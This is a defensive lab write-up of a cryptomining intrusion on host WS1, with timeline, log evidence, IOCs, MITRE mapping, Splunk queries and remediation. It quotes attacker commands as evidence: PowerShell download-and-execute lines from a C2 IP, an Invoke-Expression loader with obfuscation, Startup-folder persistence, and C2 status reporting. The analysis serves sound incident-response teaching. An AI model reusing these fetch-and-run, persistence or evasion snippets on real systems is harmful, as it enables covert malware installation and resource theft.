@@ -1,0 +1,268 @@
+# cpls Lab Writeup (Defensive / APT)
+
+**Scenario:** A financially motivated group compromised multiple organizations and deployed multi-stage payloads for covert cryptocurrency mining. The goal is to investigate one incident end-to-end: initial access, script/payload chain, persistence and full extent of compromise.
+
+**Environment**
+- Compromised host: `WS1` (RDP, user `Administrator`)
+- SIEM: Splunk (port 8000), index `complons`
+- Network capture: `C:\Program Files\Wireshark\capture.pcap` (Workstation machine)
+
+---
+
+## 1. Attack Chain Summary
+
+```
+Phishing (T1566)
+   -> PowerShell downloads microsoftupdate.vbs (172.16.92.216)
+      -> cscript runs the VBS
+         -> VBS runs hidden PowerShell with Base64 URL -> sysupdate.txt
+            -> sysupdate.txt (reversed + Base64 obfuscated loader)
+               -> downloads statement.zip -> %LOCALAPPDATA%\MyApp  (complons.exe miner)
+               -> downloads monitor -> %LOCALAPPDATA%\Systemcachefiles\monitor_9917.ps1
+               -> Startup shortcut monitor_9917.lnk (persistence)
+               -> monitor_9917.ps1: kills miner when Task Manager opens, reports to C2
+```
+
+## 2. Timeline (2026-12-17, host WS1)
+
+| Time | Event |
+|---|---|
+| 14:20:29 | `explorer.exe` spawns `powershell.exe` (EventCode 4688) which downloads `microsoftupdate.vbs` |
+| 14:20:29 | `cscript.exe` executes `microsoftupdate.vbs` from the Temp folder (4688) |
+| 14:20:29 | Hidden PowerShell decodes a Base64 URL and runs `Invoke-Expression` on `sysupdate.txt` |
+| 14:20:30 | Loader creates `Systemcachefiles` and `MyApp` directories |
+| 14:20:30 | Loader downloads `statement.zip` and `monitor`, creates the Startup shortcut and launches the monitor |
+
+## 3. Q&A with Evidence
+
+### Q1 (network capture)
+Wireshark filter used on the capture:
+```
+ip.addr == 172.16.237.156
+```
+Observed RDP (TCP 3389) TLS traffic between `13.53.105.255` and `172.16.237.156`.
+> The question text for Q1 was not part of the session notes, so fill in the exact question and answer here.
+
+### Q2 - MITRE ATT&CK technique for the social engineering initial access
+**Answer:** `T1566` (Phishing)
+
+### Q3 - C2 server IP
+**Answer:** `172.16.92.216`
+Seen in every download URL in the PowerShell logs.
+
+### Q4 - File downloaded by the initial PowerShell command
+**Answer:** `microsoftupdate.vbs`
+
+Initial command (EventCode 4688 / 4104 / 4103):
+```powershell
+iwr http://172.16.92.216/microsoftupdate -outfile $env:TEMP\microsoftupdate.vbs; cscript //nologo $env:TEMP\microsoftupdate.vbs
+```
+
+### Q5 - Full path where the VBScript was saved
+**Answer:** `C:\Users\Administrator\AppData\Local\Temp\microsoftupdate.vbs` (61 chars, matches the answer box)
+
+The log shows the 8.3 short name `C:\Users\ADMINI~1\AppData\Local\Temp\2\microsoftupdate.vbs`. The lab expected the expanded path matching the 61-character field.
+
+### Q6 - Base64-encoded URL found in the VBScript
+**Answer:**
+```
+aHR0cDovLzE3Mi4xNi45Mi4yMTYvc3lzdXBkYXRlLnR4dA==
+```
+Decodes to `http://172.16.92.216/sysupdate.txt`. Seen in the `Host Application` field of the hidden PowerShell process:
+```powershell
+powershell.exe -WindowStyle Hidden -NoProfile -ExecutionPolicy Bypass -Command & { $L = [System.Text.Encoding]::UTF8.GetString([System.Convert]::FromBase64String('aHR0cDovLzE3Mi4xNi45Mi4yMTYvc3lzdXBkYXRlLnR4dA==')); $content = (Invoke-WebRequest -Uri $L -UseBasicParsing).Content; Invoke-Expression $content }
+```
+
+### Q7 - File downloaded after decoding the Base64 URL
+**Answer:** `sysupdate.txt`
+
+### Q8 - Obfuscation techniques in the Q7 file
+**Answer:** **B. String reversal and Base64 encoding**
+
+Evidence (EventCode 4104):
+```powershell
+$base64 = $best64code.ToCharArray() ; [array]::Reverse($base64) ; $Stripped = -join $base64 ;
+$LoadCode = [System.Text.Encoding]::UTF8.GetString([System.Convert]::FromBase64String($Padded)) ;
+```
+The same pattern hides the `iex` command and the alias name, then runs: `New-Alias -Name <alias> -Value iex; & <alias> $LoadCode`.
+
+### Q9 - URL used to download the miner archive
+**Answer:** `http://172.16.92.216/statement.zip`
+
+Deobfuscated loader (4104):
+```powershell
+$UrlArchive = "http://172.16.92.216/statement.zip"
+$UrlMonitor = "http://172.16.92.216/monitor"
+```
+The archive is saved as `%TEMP%\package.zip`, extracted to `%TEMP%\extracted_files`, and moved to `%LOCALAPPDATA%\MyApp`.
+
+### Q10 - PowerShell script downloaded by the obfuscated file
+**Answer:** `monitor_9917.ps1`
+```powershell
+$MonitorPath = Join-Path $CustomTempDir -ChildPath "monitor_9917.ps1"
+Invoke-WebRequest -Uri $UrlMonitor -OutFile $MonitorPath -UseBasicParsing
+```
+
+### Q11 - SHA-256 of the PowerShell script from Q10
+Run on the compromised machine over RDP:
+```powershell
+Get-FileHash -Algorithm SHA256 "C:\Users\Administrator\AppData\Local\Systemcachefiles\monitor_9917.ps1"
+```
+**Answer:**
+```
+0F06E819C6613E392057989657A03F4507FED757F719F071032D72891553C467
+```
+
+### Q12 - Two directories created in %LOCALAPPDATA%
+**Directories:** `Systemcachefiles` and `MyApp`
+```powershell
+$CustomTempDir = Join-Path $env:LOCALAPPDATA -ChildPath "Systemcachefiles"
+$MyAppData     = Join-Path $env:LOCALAPPDATA -ChildPath "MyApp"
+```
+The answer field used the format `**************** * *****` (name, one separator character, name). Attempts with `,` and `&` were rejected and the correct separator was not confirmed, so this question was lost. **Lesson:** read the placeholder format before submitting, and do not guess from the character counter.
+
+### Q13 - Persistence mechanism
+**Answer:** **C. Shortcut in the Windows Startup folder**
+```powershell
+$StartupPath = Join-Path $env:APPDATA -ChildPath "Microsoft\Windows\Start Menu\Programs\Startup\monitor_9917.lnk"
+$Shortcut = $ScriptShell.CreateShortcut($StartupPath)
+$Shortcut.TargetPath = "powershell.exe"
+$Shortcut.Arguments = "-ExecutionPolicy Bypass -WindowStyle Hidden -File `"$MonitorPath`""
+```
+MITRE: T1547.001 (Startup Folder).
+
+### Q14 - Shortcut filename
+**Answer:** `monitor_9917.lnk`
+
+### Q15 - Miner executable
+Command run on the machine:
+```powershell
+Get-ChildItem "C:\Users\Administrator\AppData\Local\MyApp" -Recurse | Select Name, Length
+```
+Output:
+```
+Name          Length
+----          ------
+complons.exe 2904207
+```
+**Answer:** `complons.exe`
+
+### Q16 - Application checked every 10 seconds to evade detection
+`monitor_9917.ps1` is obfuscated the same way (reversed Base64). After reversing and decoding `$best64code` the real code was revealed:
+```powershell
+function IsTaskManagerRunning {
+    $taskMgr = Get-Process -Name "taskmgr" -ErrorAction SilentlyContinue
+    return $taskMgr -ne $null
+}
+...
+while ($true) {
+    ManageMiner
+    ...
+    Start-Sleep -Seconds 10
+}
+```
+**Answer:** **C. Task Manager**
+When `taskmgr` is running the script kills `complons` with `Stop-Process -Force`. Otherwise, if the internet is reachable (`Test-Connection 8.8.8.8`), it starts the miner hidden.
+
+### Q17 - Function that checks the application from Q16
+**Answer:** `IsTaskManagerRunning`
+
+### Q18 - URL and port used to send status reports to the C2
+**Answer:** `http://172.16.92.216:8080/connect.php`
+```powershell
+$ReportUrl = "http://172.16.92.216:8080/connect.php"
+Invoke-RestMethod -Uri $ReportUrl -Method Post -Body $body -ContentType "application/json"
+```
+A report is sent at startup and then every 30 loop iterations (about 5 minutes).
+
+### Q19 - First information sent in the report
+**Answer:** **A. CPU usage and miner running status**
+```powershell
+$body = @{
+    cpu_usage     = $cpu_usage
+    miner_running = $miner_stats.Running
+    total_hashes  = $miner_stats.Hashes
+    shares_found  = $miner_stats.Shares
+} | ConvertTo-Json
+```
+
+---
+
+## 4. Indicators of Compromise (IOCs)
+
+| Type | Value |
+|---|---|
+| C2 / staging IP | `172.16.92.216` |
+| C2 report endpoint | `http://172.16.92.216:8080/connect.php` |
+| Stage 1 | `http://172.16.92.216/microsoftupdate` -> `%TEMP%\microsoftupdate.vbs` |
+| Stage 2 | `http://172.16.92.216/sysupdate.txt` |
+| Miner archive | `http://172.16.92.216/statement.zip` |
+| Monitor script URL | `http://172.16.92.216/monitor` |
+| Miner | `%LOCALAPPDATA%\MyApp\complons.exe` |
+| Monitor script | `%LOCALAPPDATA%\Systemcachefiles\monitor_9917.ps1` |
+| Monitor SHA-256 | `0F06E819C6613E392057989657A03F4507FED757F719F071032D72891553C467` |
+| Persistence | `%APPDATA%\Microsoft\Windows\Start Menu\Programs\Startup\monitor_9917.lnk` |
+| Connectivity check | `8.8.8.8` (ICMP) |
+
+## 5. MITRE ATT&CK Mapping
+
+| Tactic | Technique |
+|---|---|
+| Initial Access | T1566 Phishing |
+| Execution | T1059.001 PowerShell, T1059.005 Visual Basic |
+| Persistence | T1547.001 Startup Folder |
+| Defense Evasion | T1027 Obfuscated Files or Information, T1564.003 Hidden Window, T1059 with `-ExecutionPolicy Bypass` |
+| Defense Evasion / Discovery | T1057 Process Discovery (Task Manager check) |
+| Command and Control | T1105 Ingress Tool Transfer, T1071.001 Web Protocols |
+| Impact | T1496 Resource Hijacking (cryptomining) |
+
+## 6. Detection Queries (Splunk)
+
+Suggested searches for the `complons` index (adapt field names to the sourcetype):
+
+```spl
+index=complons EventCode=4688 "powershell" "iwr"
+index=complons EventCode=4104 "Invoke-Expression" "FromBase64String"
+index=complons EventCode=4103 "Invoke-WebRequest" "172.16.92.216"
+index=complons EventCode=4688 "cscript" "microsoftupdate.vbs"
+index=complons "monitor_9917"
+index=complons "complons.exe"
+```
+
+Useful event IDs: **4688** (process creation with command line), **4104** (script block logging, shows deobfuscated code), **4103** (module/pipeline logging), **800** (PowerShell pipeline details).
+
+## 7. Analyst Commands Used
+
+```powershell
+# Hash the dropped monitor script
+Get-FileHash -Algorithm SHA256 "C:\Users\Administrator\AppData\Local\Systemcachefiles\monitor_9917.ps1"
+
+# List dropped miner files
+Get-ChildItem "C:\Users\Administrator\AppData\Local\MyApp" -Recurse | Select Name, Length
+
+# Read the (obfuscated) monitor script
+Get-Content "C:\Users\Administrator\AppData\Local\Systemcachefiles\monitor_9917.ps1"
+```
+
+Offline deobfuscation of the reversed-Base64 payload (Python):
+```python
+import base64
+s = "<contents of $best64code>"
+r = s[::-1]
+r += "=" * ((4 - len(r) % 4) % 4)
+print(base64.b64decode(r).decode("utf-8", "replace"))
+```
+
+## 8. Remediation
+
+1. Isolate `WS1` and block `172.16.92.216` (ports 80 and 8080) at the perimeter.
+2. Stop and delete `complons.exe`; remove `%LOCALAPPDATA%\MyApp` and `%LOCALAPPDATA%\Systemcachefiles`.
+3. Delete the Startup shortcut `monitor_9917.lnk` and `%TEMP%\microsoftupdate.vbs`.
+4. Reset the `Administrator` credentials and hunt for the same IOCs on other hosts.
+5. Enable and forward PowerShell Script Block Logging (4104) everywhere; restrict `.vbs`/PowerShell from user-writable paths (AppLocker/WDAC); add phishing awareness and mail filtering.
+
+## 9. Lessons Learned
+
+- 4104 script block logs expose the deobfuscated loader, so always check them first.
+- The same obfuscation (reversed Base64 + alias to `iex`) was reused in both `sysupdate.txt` and `monitor_9917.ps1`.
+- On answer fields with a placeholder (`***** * *****`), read the exact format first; the character counter only gives length, not content.
